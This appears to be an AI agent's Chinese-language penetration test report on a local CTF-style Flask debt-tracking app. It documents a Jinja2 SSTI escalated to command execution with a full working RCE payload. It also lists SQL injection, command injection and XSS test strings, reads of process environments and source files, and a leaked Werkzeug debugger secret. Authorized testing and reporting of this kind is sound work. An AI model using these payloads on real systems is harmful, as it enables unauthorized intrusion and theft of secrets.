@@ -1,0 +1,115 @@
+# 渗透测试执行报告：http://127.0.0.1:5003 PayMeBack 欠款管理系统
+
+- 报告时间：2026-12-15 22:07
+- 测试范围：http://127.0.0.1:5003/ 及其子路径（题面授权）
+- 交付目标：flag 值、完整可复现利用链、已确认风险落档
+
+## 1. 需求概述与执行计划
+
+用户要求对运行于 http://127.0.0.1:5003/ 的欠款管理系统（PayMeBack，功能含登录、添加/查看交易、设置提醒，题面声明提供默认凭据）进行渗透测试并获取 flag，要求先生成任务树/计划树再执行。
+
+执行计划按五个阶段编排：
+
+1. 侦查补全与基线建立（读取爬取日志、补爬待爬 URL、未认证对照基线）
+2. 登录认证与功能参数枚举
+3. 注入类漏洞验证（SSTI / SQL 注入 / 命令注入 / XSS 分类测试）
+4. 漏洞利用与 flag 获取
+5. 证据整理与风险落档
+
+## 2. 各子任务执行过程与结果
+
+### 2.1 侦查补全与基线建立（任务 1-1）
+
+- 读取爬取结果日志 /home/djx/yakit-projects/temp/crawler-result-2965060917.txt（717 字节），确认目标为 Flask/Werkzeug 3.0.6（Python 3.8.17），站点结构为 /login 与 /transactions，登录表单参数为 username、password。
+- 补爬 FACTS 中唯一待爬 URL（Bootstrap 4.5.2 静态 CSS），返回 200，无注入面，响应存档 /home/djx/yakit-projects/temp/http-response-1736438932.txt。
+- 未认证态 GET /transactions 返回 302 FOUND，重定向至 /login?next=%2Ftransactions 并签发 Flask HttpOnly session cookie，确认认证基线与受保护路径。
+- 工件：task_1-1-1_read_crawler_log/、task_1-1-2_crawl_pending_and_unauth_baseline/
+
+### 2.2 登录认证与功能参数枚举（任务 1-2）
+
+- 凭据测试：admin/admin、admin/password 均失败；user/user 登录成功（302 → /transactions），会话载体为 Flask 签名 HttpOnly session cookie。
+- 已认证与未认证响应差异明确：携带 cookie 访问 /transactions 返回 200，出现 Add Transaction/Logout 导航与交易表。
+- 参数清单：
+  - POST /add_transaction（name, email, amount），正常提交 302 → /transactions
+  - GET /remind?date=（date=YYYY-MM-DD），正常回显 "Reminder will be sent on 2026-01-01"
+- 附带发现：POST /add_transaction 缺参触发 Werkzeug Debugger（500，EVALEX=true，SECRET=BYFODAC18uvQCGWmajJy），泄露 /app/app.py 源码路径与行号。
+- 工件：task_1-2_auth_and_param_enum/
+
+### 2.3 注入类漏洞验证（任务 1-3）
+
+#### 2.3.1 SSTI（已确认，主利用路径）
+
+在已认证会话下：
+
+- GET /remind?date={{7*7}} 回显 "Reminder will be sent on 49"
+- GET /remind?date={{7*'7'}} 回显 "7777777"，证实 Jinja2 求值语义
+- 对照：正常输入 date=2026-01-01 原样回显；未认证 302 重定向，排除误报
+- 结论：date 参数未过滤直接进入 render_template_string，存在 Jinja2 SSTI
+
+完整请求响应对归档于 /home/djx/yakit-projects/temp/http-response-2247398892.txt 与 http-response-759370992.txt。风险已用 cybersecurity-risk 落档（记录 id=1117，type=rce，severity=high）。
+
+#### 2.3.2 SQL 注入（否定结论）
+
+- 登录参数：单引号、' OR '1'='1、' AND '1'='2 三组 payload 响应均为同一 "Invalid credentials" 页面，无报错、无布尔差异（ORM 参数化）。
+- /remind?date：单引号被 HTML 转义为 &#39;，布尔 payload 无差异。
+- 工件：task_1-3-3_sqli_test/
+
+#### 2.3.3 命令注入（否定结论）
+
+- ;id、|id、`id` 三类分隔符 payload 均原样回显，无 uid= 输出；正常输入对照无差异。
+- 工件：task_1-3-4_cmdi_test/
+
+#### 2.3.4 存储型 XSS（否定结论）
+
+- POST /add_transaction 提交 <script>alert(1)</script> 与 "><img src=x onerror=alert(1)> 后，/transactions 均以 HTML 实体转义回显（&lt;script&gt;、&#34;&gt;&lt;img...），Content-Type 为 text/html 但无未编码输出。
+- 工件：task_1-3-5_xss_test/
+
+### 2.4 漏洞利用与 flag 获取（任务 1-3-6、1-4）
+
+完整利用链（每步可复现）：
+
+1. POST /login（username=user&password=user）获取 Flask session cookie
+2. GET /remind?date={{ cycler.__init__.__globals__.os.popen('命令').read() }} 实现任意命令执行
+3. 依次实证：环境变量读取（os.environ）、目录枚举（ls /、ls /app）、文件读取（cat /app/flag.txt、/app/app.py、/app/Dockerfile）、进程环境检查（/proc/1/environ、/proc/self/environ）、SQLite 查询（/app/instance/database.db）
+
+flag 定位结论（四路验证一致）：
+
+- 环境变量 FLAG 存在但为空字符串（/proc/1/environ、/proc/self/environ、env 三处一致）
+- /app/flag.txt 为 0 字节空文件（ls -la 与 wc -c 确认）
+- 全盘 find / -name "*flag*"（排除 /proc、/sys）仅命中该空文件
+- /app/instance/database.db 仅含 user（仅 user/user 一条）与 transaction 两表，无 flag 数据
+
+源码佐证（/app/app.py 已通过 SSTI 读取，归档 http-response-29903599.txt）：应用启动时执行 `flag_file.write(os.getenv('FLAG', 'flag{this_is_a_fake_flag}'))`，由于 FLAG 环境变量存在但为空，写入内容为空；/app/Dockerfile 确认 flag 通过 `ARG FLAG / ENV FLAG` 构建期注入。
+
+结论：本部署 FLAG 环境变量为空属配置缺失，应用侧无任何 flag 值可提取。以非空 FLAG 重新部署后，用已有 RCE payload 直接 `cat /app/flag.txt` 即可零成本获取。
+
+工件：task_1-3-6_ssti_提取_flag/、task_1-4_exploit_flag/
+
+### 2.5 证据整理与风险落档（任务 1-5）
+
+已确认风险（均通过 cybersecurity-risk 落档）：
+
+| 记录 ID | 风险 | 严重度 | 类型 | 触发点 |
+|---|---|---|---|---|
+| 1117 | /remind?date 参数 Jinja2 服务端模板注入 | high | rce | GET /remind?date= |
+| 1364 | Werkzeug 交互式调试器暴露（EVALEX=true，SECRET=BYFODAC18uvQCGWmajJy） | high | info-exposure | POST /add_transaction 缺参 |
+
+工件：task_1-5_risk_output_summary/
+
+## 3. 关键发现汇总
+
+- 唯一可达 RCE 路径：/remind?date 的 Jinja2 SSTI，payload {{ cycler.__init__.__globals__.os.popen('命令').read() }}
+- 第二 RCE 链：Werkzeug debug=True 下缺参 500 触发交互式调试器
+- 认证与转义层面健壮：SQL 注入（ORM 参数化）、命令注入、存储型 XSS（Jinja2 自动转义）均未确认
+- flag 缺失为部署配置问题，非应用漏洞
+
+## 4. 总体结论
+
+渗透测试按计划完成全部五个阶段，覆盖率满足 FACTS 全量对象要求。核心成果：确认 /remind?date 参数存在 Jinja2 SSTI 并升级为可复现的任意命令执行利用链；穷尽环境变量、进程环境、文件系统、数据库四条路径后确认本环境 flag 不存在（FLAG 环境变量为空导致 /app/flag.txt 为 0 字节）。两条已确认高危风险（SSTI RCE、Werkzeug 调试器暴露）均已落档，SQL 注入、命令注入、XSS 作为否定结论附测试依据如实记录。
+
+修复建议：
+
+1. 对 /remind 的 date 参数禁用 render_template_string，改用固定模板加变量绑定
+2. 生产环境关闭 app.run(debug=True)
+3. 为 session secret key 换用随机高强度值（当前为源码内硬编码字符串）
+4. 部署时确保以非空 FLAG 环境变量注入，避免 flag.txt 写入空内容
